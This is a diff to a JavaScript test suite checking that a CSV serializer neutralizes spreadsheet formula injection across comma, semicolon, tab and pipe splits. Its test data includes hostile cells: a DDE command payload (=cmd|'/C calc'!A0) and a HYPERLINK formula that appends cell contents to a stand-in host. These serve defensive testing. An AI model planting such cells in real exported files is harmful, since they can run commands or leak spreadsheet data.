@@ -52,21 +52,143 @@ test("a saved cell with a semicolon, a tab or a pipe is quoted", () => {
   assert.equal(csv.serialize([["a;b", `a${TAB}b`, "a|b", "plain", "a b"]]), `"a;b","a${TAB}b","a|b",plain,a b`);
 });
 
-test("no part of a saved cell after a semicolon or a tab can start a formula", () => {
-  const payload = "x;=cmd|'/C calc'!A0";
-  assert.equal(csv.safeCell(payload), "'" + payload);
-  assert.equal(csv.serialize([[payload]]), `"'x;=cmd|'/C calc'!A0"`);
-  [`x;=1+1`, `x;+cmd`, `x;-cmd`, `x;@sum`, `x${TAB}=1+1`, `x${TAB}@sum`, `a;b;=c`, `a; =c`, `a;${TAB}-c`, `+1 555${TAB}-2-3`, `-40;=x`].forEach((value) => {
-    const saved = csv.safeCell(value);
-    assert.equal(saved, "'" + value, JSON.stringify(value));
-    // The whole cell is marked as text and quoted, so it stays one cell.
-    assert.equal(csv.serialize([[value]]), `"'${value}"`, JSON.stringify(value));
+// A saved file is checked the way a spreadsheet program could read it: split
+// on a comma, a semicolon, a tab or a pipe, by a reader that follows quotes
+// and by one that does not, with every line break starting a new row.
+const SEPARATORS = [",", ";", TAB, "|"];
+
+function naiveFields(text, separator) {
+  return text.split(/\r\n|\r|\n/).flatMap((line) => line.split(separator));
+}
+
+// A field that opens with a quote runs to its closing quote, and whatever
+// follows up to the next separator or line break is added to it.
+function quoteAwareFields(text, separator) {
+  const fields = [];
+  let index = 0;
+  while (index <= text.length) {
+    let field = "";
+    if (text[index] === '"') {
+      index++;
+      while (index < text.length) {
+        if (text[index] === '"' && text[index + 1] === '"') {
+          field += '"';
+          index += 2;
+        } else if (text[index] === '"') {
+          index++;
+          break;
+        } else field += text[index++];
+      }
+    }
+    while (index < text.length && text[index] !== separator && text[index] !== "\n" && text[index] !== "\r") field += text[index++];
+    fields.push(field);
+    if (text[index] === "\r" && text[index + 1] === "\n") index++;
+    index++;
+  }
+  return fields;
+}
+
+// True for a field a spreadsheet program could run: after any spaces and
+// quotes it starts with a formula character and is not a plain signed number
+// or a phone number.
+function couldRun(field) {
+  const body = field.replace(/^[\s"]+/, "").replace(/[\s"]+$/, "");
+  return /^[=+\-@]/.test(body) && !/^[+-]\d[\d,]*(\.\d+)?$/.test(body) && !/^\+\d[\d\s().-]*$/.test(body);
+}
+
+function assertNothingRuns(text, label) {
+  SEPARATORS.forEach((separator) => {
+    [naiveFields, quoteAwareFields].forEach((split) => {
+      split(text, separator).forEach((field) => {
+        assert.equal(couldRun(field), false, `${label}: split on ${JSON.stringify(separator)} by ${split.name}, the field ${JSON.stringify(field)} could run`);
+      });
+    });
   });
-  // A cell with nothing to run is left as it is, and so is a signed number after a semicolon.
-  ["a;b", "a; b", `a${TAB}b`, "a;-40", "a;+1 555 010 0199", "x-1;y=2", "a|=b", "red; green; blue"].forEach((value) => assert.equal(csv.safeCell(value), value, JSON.stringify(value)));
-  // The saved text reads back as one cell, with the mark in front.
-  const back = csv.parse(csv.serialize([["h1", "h2"], [payload, "ok"]]) + "\r\n");
-  assert.deepEqual(back.rows, [["'" + payload, "ok"]]);
+}
+
+const HOSTILE_CELLS = [
+  'Acme;=HYPERLINK("http://x.example/"&A1;"open");z',
+  "x;=cmd|'/C calc'!A0",
+  `x${TAB}=1+1`,
+  "x|=1+1|z",
+  "two lines\n=1+1;",
+  "two lines\r\n@sum",
+  "old style\r-cmd",
+  " =1+1",
+  `${TAB}=1+1`,
+  "  @sum;  +cmd",
+  "a,=1+1",
+  'a;"=1+1"',
+  'a|" =1+1',
+  `a;${TAB}-c`,
+  `+1 555${TAB}-2-3`,
+  "-40;=x",
+  "=1+1",
+  "-1+1",
+  "a;b;=c|@d,+e",
+];
+
+test("the check itself sees a formula after each separator and after a line break", () => {
+  // Saved bare, each of these would run, so the check has to find them.
+  [`a,b;=1+1`, `a,"b;=1+1"`, `a,x${TAB}=1+1`, "a,x|=1+1", 'a,"x\n=1+1"', "a, =1+1", 'a,"b;""=1+1"""'].forEach((text) => {
+    assert.throws(() => assertNothingRuns(text, "bare"), /could run/, JSON.stringify(text));
+  });
+  ["a,b;c", "a,-40,+1 555 010 0199", `a,"x;'=1+1"`, "a,'=1+1"].forEach((text) => assertNothingRuns(text, "safe"));
+});
+
+test("no part of a saved cell can start a formula, whatever the saved file is split on", () => {
+  HOSTILE_CELLS.forEach((cell) => {
+    // The cell is never the first of its line, and never the last.
+    const text = csv.serialize([["Row", "Name", "Note"], [2, cell, "ok"], [3, "plain", cell]]) + "\r\n";
+    assertNothingRuns(text, JSON.stringify(cell));
+    // Read by the rules it is still one cell, with its marks in it.
+    const back = csv.parse(text);
+    assert.equal(back.rows.length, 2, JSON.stringify(cell));
+    assert.equal(back.rows[0][1], csv.safeCell(cell));
+  });
+  // The mark goes before each part that could run, and nowhere else.
+  assert.equal(csv.safeCell("x;=cmd"), "x;'=cmd");
+  assert.equal(csv.safeCell(`x${TAB}=1+1`), `x${TAB}'=1+1`);
+  assert.equal(csv.safeCell("x|=1+1|z"), "x|'=1+1|z");
+  assert.equal(csv.safeCell("two lines\n=1+1;"), "two lines\n'=1+1;");
+  assert.equal(csv.safeCell(" =1+1"), "' =1+1");
+  assert.equal(csv.safeCell("a; =c"), "a;' =c");
+  assert.equal(csv.safeCell("a,=1+1"), "a,'=1+1");
+  assert.equal(csv.safeCell('a;"=1+1"'), `a;'"=1+1"`);
+  assert.equal(csv.safeCell("=a;=b"), "'=a;'=b");
+  assert.equal(csv.safeCell(`${TAB}=1+1`), `'${TAB}'=1+1`);
+  assert.equal(csv.safeCell(`+1 555${TAB}-2-3`), `'+1 555${TAB}'-2-3`);
+  // A signed number or a phone number inside a longer cell is a part like any other.
+  assert.equal(csv.safeCell("a;-40"), "a;'-40");
+  assert.equal(csv.safeCell("a; -40"), "a;' -40");
+  assert.equal(csv.safeCell("a;+1 555 010 0199"), "a;'+1 555 010 0199");
+  assert.equal(csv.safeCell("1|-2|+3.5"), "1|'-2|'+3.5");
+  assert.equal(csv.safeCell("+1 555\n-2-3"), "'+1 555\n'-2-3");
+  assert.equal(csv.serialize([["n", "x;=cmd|'/C calc'!A0"]]), `n,"x;'=cmd|'/C calc'!A0"`);
+  // A cell with nothing to run is left as it is: text, and a cell that is a plain signed number or a phone number as a whole.
+  ["a;b", "a; b", `a${TAB}b`, "-40", "+0.5", "+1 555 010 0199", "+1 (555) 010-0199", "x-1;y=2", "a|b", "red; green; blue", "-1,250.50", "Smith, Ana", "a\nb", "1|2|3.5"].forEach((value) => assert.equal(csv.safeCell(value), value, JSON.stringify(value)));
+});
+
+test("a file saved by a real script holds nothing a spreadsheet program could run, whatever it is split on", (t) => {
+  const dir = tempDir(t);
+  const quoted = (value) => '"' + value.replace(/"/g, '""') + '"';
+  // The deal name is the third column of the input and the fourth of the saved file.
+  const deals = write(dir, "deals.csv", "Rep,Amount,Deal,Notes\n" + HOSTILE_CELLS.map((cell) => `Ana Okafor,100,${quoted(cell)},${quoted(cell)}`).join("\n") + "\n");
+  const out = path.join(dir, "out.csv");
+  const result = commission(deals, "--plan", path.join(skillsDir, "sales-commission", "sample", "plan.json"), "--out", out);
+  assert.equal(result.code, 0, result.err);
+  const text = fs.readFileSync(out, "utf8");
+  assertNothingRuns(text, "commission.js --out");
+  const saved = csv.parse(text);
+  assert.equal(saved.rows.length, HOSTILE_CELLS.length);
+  assert.equal(saved.rows[0][3], `Acme;'=HYPERLINK("http://x.example/"&A1;"open");z`);
+  assert.match(text, /^2,Ana Okafor,100,"Acme;'=HYPERLINK\(""http:\/\/x\.example\/""&A1;""open""\);z",/m);
+  // A renewal file saved by another script is held to the same check.
+  const accounts = write(dir, "accounts.csv", "Account,Renewal Date,Amount,Notes\n" + HOSTILE_CELLS.map((cell) => `${quoted(cell)},2027-03-01,10,${quoted(cell)}`).join("\n") + "\n");
+  const calendar = path.join(dir, "calendar.csv");
+  const second = renewals(accounts, "--today", "2027-01-01", "--out", calendar);
+  assert.equal(second.code, 0, second.err);
+  assertNothingRuns(fs.readFileSync(calendar, "utf8"), "renewals.js --out");
 });
 
 // ---- Row numbers are the rows of the file ----
@@ -220,7 +342,7 @@ test("commission.js refuses a plan and deals whose commission cannot be held exa
     const result = commission(deals, "--plan", plan, ...extra);
     assert.equal(result.code, 2);
     assert.equal(result.out, "");
-    assert.equal(result.err, "The commission of Rep is too large to give exactly. It passes 90,071,992,547,409.91. Check the quota, the on-target commission and the deal amounts.");
+    assert.equal(result.err, "The commission of Rep is too large to give exactly. It passes 50,000,000,000,000.00. Check the quota, the on-target commission and the deal amounts.");
   });
   const small = write(dir, "small.csv", "rep,amount\nRep,0.01\n");
   const rate = commission(small, "--plan", plan, "--json");
